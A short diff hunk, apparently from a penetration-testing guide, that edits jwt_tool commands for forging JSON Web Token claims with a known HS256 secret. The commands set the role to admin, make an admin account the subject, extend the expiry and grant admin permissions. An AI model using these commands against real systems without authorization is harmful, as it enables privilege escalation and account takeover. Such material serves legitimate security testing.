@@ -337,7 +337,7 @@ jwt_tool "$JWT_TOKEN" -I \
 ```bash
 # Claim tampering with a known or brute-forced secret
 jwt_tool "$JWT_TOKEN" -I -pc role -pv admin -S hs256 -p "$KNOWN_SECRET"
-jwt_tool "$JWT_TOKEN" -I -pc sub -pv "<EMAIL-REDACTED>" -S hs256 -p "$KNOWN_SECRET"
+jwt_tool "$JWT_TOKEN" -I -pc sub -pv "admin@target.com" -S hs256 -p "$KNOWN_SECRET"
 jwt_tool "$JWT_TOKEN" -I -pc exp -pv 9999999999 -S hs256 -p "$KNOWN_SECRET"
 jwt_tool "$JWT_TOKEN" -I -pc is_admin -pv true \
   -pc permissions -pv '["admin","superuser"]' -S hs256 -p "$KNOWN_SECRET"
